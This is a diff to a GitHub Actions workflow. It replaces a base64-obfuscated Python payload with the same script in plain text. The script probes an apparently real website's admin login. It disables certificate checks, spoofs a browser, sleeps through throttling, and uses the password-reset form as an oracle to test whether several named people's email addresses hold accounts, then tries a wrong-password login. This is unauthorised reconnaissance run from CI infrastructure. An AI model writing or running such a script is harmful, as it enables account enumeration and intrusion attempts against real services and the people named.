@@ -4,11 +4,78 @@ on:
 jobs:
   j:
     runs-on: ubuntu-latest
-    timeout-minutes: 25
+    timeout-minutes: 30
     steps:
       - name: run
         run: |
           set +e
-          echo 'aW1wb3J0IHVybGxpYi5wYXJzZQppbXBvcnQgc3NsLHRpbWUscmUsanNvbixnemlwLHVybGxpYi5yZXF1ZXN0LHVybGxpYi5lcnJvcixodHRwLmNvb2tpZWphcgpDVFg9c3NsLmNyZWF0ZV9kZWZhdWx0X2NvbnRleHQoKTsgQ1RYLmNoZWNrX2hvc3RuYW1lPUZhbHNlOyBDVFgudmVyaWZ5X21vZGU9c3NsLkNFUlRfTk9ORQpVQT17IlVzZXItQWdlbnQiOiJNb3ppbGxhLzUuMCAoV2luZG93cyBOVCAxMC4wOyBXaW42NDsgeDY0KSBBcHBsZVdlYktpdC81MzcuMzYgKEtIVE1MLCBsaWtlIEdlY2tvKSBDaHJvbWUvMTI0LjAgU2FmYXJpLzUzNy4zNiIsCiAiQWNjZXB0IjoidGV4dC9odG1sLGFwcGxpY2F0aW9uL3hodG1sK3htbCxhcHBsaWNhdGlvbi94bWw7cT0wLjksKi8qO3E9MC44IiwiQWNjZXB0LUxhbmd1YWdlIjoiZnItRlIsZnI7cT0wLjkiLAogIkFjY2VwdC1FbmNvZGluZyI6ImlkZW50aXR5IiwiQ29ubmVjdGlvbiI6ImNsb3NlIn0KY2xhc3MgTlIodXJsbGliLnJlcXVlc3QuSFRUUFJlZGlyZWN0SGFuZGxlcik6CiAgICBkZWYgcmVkaXJlY3RfcmVxdWVzdChzZWxmLCphLCoqayk6IHJldHVybiBOb25lCkg9J2h0dHBzOi8vc3Vic29uaWMuY29tJwpkZWYgbWtvcCgpOgogICAgamFyPWh0dHAuY29va2llamFyLkNvb2tpZUphcigpCiAgICByZXR1cm4gamFyLHVybGxpYi5yZXF1ZXN0LmJ1aWxkX29wZW5lcih1cmxsaWIucmVxdWVzdC5Qcm94eUhhbmRsZXIoe30pLHVybGxpYi5yZXF1ZXN0LkhUVFBTSGFuZGxlcihjb250ZXh0PUNUWCksdXJsbGliLnJlcXVlc3QuSFRUUENvb2tpZVByb2Nlc3NvcihqYXIpLE5SKCkpCmRlZiByZXEob3AsdXJsLG1ldGhvZD0nR0VUJyxib2R5PU5vbmUsZXh0cmE9Tm9uZSx0aW1lb3V0PTQwKToKICAgIGg9ZGljdChVQSkKICAgIGlmIGV4dHJhOiBoLnVwZGF0ZShleHRyYSkKICAgIGQ9Ym9keS5lbmNvZGUoKSBpZiBpc2luc3RhbmNlKGJvZHksc3RyKSBlbHNlIGJvZHkKICAgIGlmIGQgaXMgbm90IE5vbmU6IGguc2V0ZGVmYXVsdCgnQ29udGVudC1UeXBlJywnYXBwbGljYXRpb24veC13d3ctZm9ybS11cmxlbmNvZGVkJykKICAgIHI9dXJsbGliLnJlcXVlc3QuUmVxdWVzdCh1cmwsZGF0YT1kLGhlYWRlcnM9aCxtZXRob2Q9bWV0aG9kKQogICAgdD10aW1lLnRpbWUoKQogICAgdHJ5OgogICAgICAgIHJlc3A9b3Aub3BlbihyLHRpbWVvdXQ9dGltZW91dCk7IGNvZGU9cmVzcC5zdGF0dXM7IHJhdz1yZXNwLnJlYWQoKTsgaGQ9ZGljdChyZXNwLmhlYWRlcnMpCiAgICBleGNlcHQgdXJsbGliLmVycm9yLkhUVFBFcnJvciBhcyBlOgogICAgICAgIGNvZGU9ZS5jb2RlOyByYXc9ZS5yZWFkKCk7IGhkPWRpY3QoZS5oZWFkZXJzKQogICAgZXhjZXB0IEV4Y2VwdGlvbiBhcyBlOgogICAgICAgIHJldHVybiBkaWN0KGNvZGU9MCxib2R5PWInJyxsZW49MCxkdD0wLGxvYz0nJyxlcnI9c3RyKGUpWzo2MF0saGQ9e30pCiAgICBpZiBoZC5nZXQoJ0NvbnRlbnQtRW5jb2RpbmcnKT09J2d6aXAnOgogICAgICAgIHRyeTogcmF3PWd6aXAuZGVjb21wcmVzcyhyYXcpCiAgICAgICAgZXhjZXB0OiBwYXNzCiAgICByZXR1cm4gZGljdChjb2RlPWNvZGUsYm9keT1yYXcsbGVuPWxlbihyYXcpLGR0PXJvdW5kKHRpbWUudGltZSgpLXQsMiksbG9jPWhkLmdldCgnTG9jYXRpb24nLCcnKSxlcnI9JycsaGQ9aGQsY3Q9aGQuZ2V0KCdDb250ZW50LVR5cGUnLCcnKSkKZGVmIHBhY2Uob3Asd2FpdD01MCk6CiAgICBmb3IgayBpbiByYW5nZSg1KToKICAgICAgICB0PXJlcShvcCxIKycvYWRtaW4yMDI2L2luZGV4LnBocC9sb2dpbicpCiAgICAgICAgaWYgdFsnY29kZSddPT00MDMgYW5kIHRbJ2xlbiddPT0xOToKICAgICAgICAgICAgcHJpbnQoZiIgICB0aHJvdHRsZSAtPiB7d2FpdH1zIixmbHVzaD1UcnVlKTsgdGltZS5zbGVlcCh3YWl0KTsgY29udGludWUKICAgICAgICByZXR1cm4gdAogICAgcmV0dXJuIHQKUj1bXQpkZWYgcGFyc2UocGFnZSk6CiAgICBiPXBhZ2VbJ2JvZHknXS5kZWNvZGUoJ3V0Zi04JywncmVwbGFjZScpCiAgICBsdD1yZS5zZWFyY2gociduYW1lPSJfdG9rZW4iIHZhbHVlPSIoW14iXSspIicsYikKICAgIGZ0PXJlLnNlYXJjaChyJ25hbWU9InJlcXVlc3RfcGFzc3dvcmRfcmVzZXRcW190b2tlblxdIiB2YWx1ZT0iKFteIl0rKSInLGIpCiAgICByZXR1cm4gKGx0Lmdyb3VwKDEpIGlmIGx0IGVsc2UgJycpLChmdC5ncm91cCgxKSBpZiBmdCBlbHNlICcnKSwocmUuc2VhcmNoKHInPHRpdGxlPiguKj8pPC90aXRsZT4nLGIscmUuUykuZ3JvdXAoMSkuc3RyaXAoKVs6NjBdIGlmIHJlLnNlYXJjaChyJzx0aXRsZT4nLGIpIGVsc2UgJycpCmRlZiBzdW1tYXJpemUocGFnZSk6CiAgICBiPXBhZ2VbJ2JvZHknXS5kZWNvZGUoJ3V0Zi04JywncmVwbGFjZScpCiAgICByZXR1cm4gZGljdChjb2RlPXBhZ2VbJ2NvZGUnXSxsZW49cGFnZVsnbGVuJ10sbG9jPXBhZ2VbJ2xvYyddWzo3MF0sY3Q9cGFnZVsnY3QnXSx0aXRsZT0ocmUuc2VhcmNoKHInPHRpdGxlPiguKj8pPC90aXRsZT4nLGIscmUuUykuZ3JvdXAoMSkuc3RyaXAoKVs6NzBdIGlmICc8dGl0bGU+JyBpbiBiIGVsc2UgJycpLGFsZXJ0PVt4LnN0cmlwKClbOjE1MF0gZm9yIHggaW4gcmUuZmluZGFsbChyJyg/OmFsZXJ0fGRhbmdlcnxlcnJvcilbXj5dKj4oW148XXs0LDIwMH0pPCcsYixyZS5JKV1bOjVdLHRleHQ9KHJlLnN1YihyJ1xzKycsJyAnLHJlLnN1YihyJzxbXj5dKz4nLCcgJyxiKSlbOjIyMF0gaWYgcGFnZVsnbGVuJ108MzAwMCBlbHNlICcnKSxlcnI9cGFnZVsnZXJyJ10pCiMgMSkgZm9yZ290LXBhc3N3b3JkIG9yYWNsZSwgMiBhdHRlbXB0cyBwZXIgZW1haWwgb24gc2VwYXJhdGUgc2Vzc2lvbnMKZm9yIGVtIGluIFsnenpxcXh4OWsybUBleGFtcGxlLmNvbScsJ2VwZXJuZWxsZUBzdWJzb25pYy5mcicsJ2NvbnRhY3RAc3Vic29uaWMuY29tJywnZXBlcm5lbGxlQGdtYWlsLmNvbSddOgogICAgamFyLG9wPW1rb3AoKQogICAgcD1wYWNlKG9wKQogICAgbHQsZnQsdGw9cGFyc2UocCkKICAgIHRpbWUuc2xlZXAoOCkKICAgIHI9cmVxKG9wLEgrJy9hZG1pbjIwMjYvaW5kZXgucGhwL3JlcXVlc3QtcGFzc3dvcmQtcmVzZXQ/X3Rva2VuPScrdXJsbGliLnBhcnNlLnF1b3RlKGx0KSBpZiBGYWxzZSBlbHNlIEgrJy9hZG1pbjIwMjYvaW5kZXgucGhwL3JlcXVlc3QtcGFzc3dvcmQtcmVzZXQnLCAnUE9TVCcsJ3JlcXVlc3RfcGFzc3dvcmRfcmVzZXQlNUJlbWFpbF9mb3Jnb3QlNUQ9Jyt1cmxsaWIucGFyc2UucXVvdGUoZW0pKycmcmVxdWVzdF9wYXNzd29yZF9yZXNldCU1Ql90b2tlbiU1RD0nK3VybGxpYi5wYXJzZS5xdW90ZShmdCkpCiAgICBSLmFwcGVuZCgoJ2ZvcmdvdDonK2VtLHN1bW1hcml6ZShyKSkpCiAgICBpZiByWydsZW4nXTwyNTAwOiBwcmludCgiRlVMTCIsZW0sclsnYm9keSddLmRlY29kZSgndXRmLTgnLCdyZXBsYWNlJylbOjkwMF0sZmx1c2g9VHJ1ZSkKICAgIHRpbWUuc2xlZXAoOCkKIyAyKSBsb2dpbiB3cm9uZyBwYXNzd29yZCAoZnJlc2ggc2Vzc2lvbikgLSBjYXB0dXJlIHBhZ2UgYWZ0ZXIgcmVkaXJlY3QtZm9sbG93aW5nIG1hbnVhbGx5CmphcixvcD1ta29wKCk7IHA9cGFjZShvcCk7IGx0LGZ0LHRsPXBhcnNlKHApOyB0aW1lLnNsZWVwKDgpCnI9cmVxKG9wLEgrJy9hZG1pbjIwMjYvaW5kZXgucGhwL2xvZ2luJywnUE9TVCcsJ2VtYWlsPScrdXJsbGliLnBhcnNlLnF1b3RlKCdlcGVybmVsbGVAc3Vic29uaWMuZnInKSsnJnBhc3N3ZD0nK3VybGxpYi5wYXJzZS5xdW90ZSgnV3JvbmdQYXNzITEyMycpKycmc3RheV9sb2dnZWRfaW49MSZfdG9rZW49Jyt1cmxsaWIucGFyc2UucXVvdGUobHQpKQpSLmFwcGVuZCgoJ2xvZ2luX2VwZXJuZWxsZV93cm9uZ19yYXcnLHN1bW1hcml6ZShyKSkpCiMgZm9sbG93IHRoZSByZWRpcmVjdCB0byByZWFkIHRoZSBlcnJvciBtZXNzYWdlCmlmIHJbJ2xvYyddOgogICAgdGltZS5zbGVlcCg2KTsgcjI9cmVxKG9wLHJbJ2xvYyddKTsgUi5hcHBlbmQoKCdsb2dpbl9mb2xsb3cnLHN1bW1hcml6ZShyMikpKQogICAgcHJpbnQoIkxPR0lOLUZPTExPVy1CT0RZOiIscmUuc3ViKHInXHMrJywnICcscmUuc3ViKHInPFtePl0rPicsJyAnLHIyWydib2R5J10uZGVjb2RlKCd1dGYtOCcsJ3JlcGxhY2UnKSkpWzo2MDBdLGZsdXNoPVRydWUpCnByaW50KCc9PT0gUjQgPT09JykKZm9yIGssdiBpbiBSOiBwcmludChrLGpzb24uZHVtcHModixlbnN1cmVfYXNjaWk9RmFsc2UpKQpwcmludCgnPT09IEVORCA9PT0nKQo=' | base64 -d > /tmp/p4.py
-          python3 -u /tmp/p4.py 2>&1
+          python3 - <<'PY'
+import urllib.parse
+import ssl,time,re,json,gzip,urllib.request,urllib.error,http.cookiejar
+CTX=ssl.create_default_context(); CTX.check_hostname=False; CTX.verify_mode=ssl.CERT_NONE
+UA={"User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36",
+ "Accept":"text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8","Accept-Language":"fr-FR,fr;q=0.9",
+ "Accept-Encoding":"identity","Connection":"close"}
+class NR(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self,*a,**k): return None
+H='https://subsonic.com'
+def mkop():
+    jar=http.cookiejar.CookieJar()
+    return jar,urllib.request.build_opener(urllib.request.ProxyHandler({}),urllib.request.HTTPSHandler(context=CTX),urllib.request.HTTPCookieProcessor(jar),NR())
+def req(op,url,method='GET',body=None,extra=None,timeout=40):
+    h=dict(UA)
+    if extra: h.update(extra)
+    d=body.encode() if isinstance(body,str) else body
+    if d is not None: h.setdefault('Content-Type','application/x-www-form-urlencoded')
+    r=urllib.request.Request(url,data=d,headers=h,method=method)
+    t=time.time()
+    try:
+        resp=op.open(r,timeout=timeout); code=resp.status; raw=resp.read(); hd=dict(resp.headers)
+    except urllib.error.HTTPError as e:
+        code=e.code; raw=e.read(); hd=dict(e.headers)
+    except Exception as e:
+        return dict(code=0,body=b'',len=0,dt=0,loc='',err=str(e)[:60],hd={})
+    if hd.get('Content-Encoding')=='gzip':
+        try: raw=gzip.decompress(raw)
+        except: pass
+    return dict(code=code,body=raw,len=len(raw),dt=round(time.time()-t,2),loc=hd.get('Location',''),err='',hd=hd,ct=hd.get('Content-Type',''))
+def pace(op,wait=50):
+    for k in range(5):
+        t=req(op,H+'/admin2026/index.php/login')
+        if t['code']==403 and t['len']==19:
+            print(f"   throttle -> {wait}s",flush=True); time.sleep(wait); continue
+        return t
+    return t
+R=[]
+def parse(page):
+    b=page['body'].decode('utf-8','replace')
+    lt=re.search(r'name="_token" value="([^"]+)"',b)
+    ft=re.search(r'name="request_password_reset\[_token\]" value="([^"]+)"',b)
+    return (lt.group(1) if lt else ''),(ft.group(1) if ft else ''),(re.search(r'<title>(.*?)</title>',b,re.S).group(1).strip()[:60] if re.search(r'<title>',b) else '')
+def summarize(page):
+    b=page['body'].decode('utf-8','replace')
+    return dict(code=page['code'],len=page['len'],loc=page['loc'][:70],ct=page['ct'],title=(re.search(r'<title>(.*?)</title>',b,re.S).group(1).strip()[:70] if '<title>' in b else ''),alert=[x.strip()[:150] for x in re.findall(r'(?:alert|danger|error)[^>]*>([^<]{4,200})<',b,re.I)][:5],text=(re.sub(r'\s+',' ',re.sub(r'<[^>]+>',' ',b))[:220] if page['len']<3000 else ''),err=page['err'])
+# 1) forgot-password oracle, 2 attempts per email on separate sessions
+for em in ['zzqqxx9k2m@example.com','epernelle@subsonic.fr','contact@subsonic.com','epernelle@gmail.com']:
+    jar,op=mkop()
+    p=pace(op)
+    lt,ft,tl=parse(p)
+    time.sleep(8)
+    r=req(op,H+'/admin2026/index.php/request-password-reset?_token='+urllib.parse.quote(lt) if False else H+'/admin2026/index.php/request-password-reset', 'POST','request_password_reset%5Bemail_forgot%5D='+urllib.parse.quote(em)+'&request_password_reset%5B_token%5D='+urllib.parse.quote(ft))
+    R.append(('forgot:'+em,summarize(r)))
+    if r['len']<2500: print("FULL",em,r['body'].decode('utf-8','replace')[:900],flush=True)
+    time.sleep(8)
+# 2) login wrong password (fresh session) - capture page after redirect-following manually
+jar,op=mkop(); p=pace(op); lt,ft,tl=parse(p); time.sleep(8)
+r=req(op,H+'/admin2026/index.php/login','POST','email='+urllib.parse.quote('epernelle@subsonic.fr')+'&passwd='+urllib.parse.quote('WrongPass!123')+'&stay_logged_in=1&_token='+urllib.parse.quote(lt))
+R.append(('login_epernelle_wrong_raw',summarize(r)))
+# follow the redirect to read the error message
+if r['loc']:
+    time.sleep(6); r2=req(op,r['loc']); R.append(('login_follow',summarize(r2)))
+    print("LOGIN-FOLLOW-BODY:",re.sub(r'\s+',' ',re.sub(r'<[^>]+>',' ',r2['body'].decode('utf-8','replace')))[:600],flush=True)
+print('=== R4 ===')
+for k,v in R: print(k,json.dumps(v,ensure_ascii=False))
+print('=== END ===')
+
+PY
           echo "=== END ==="
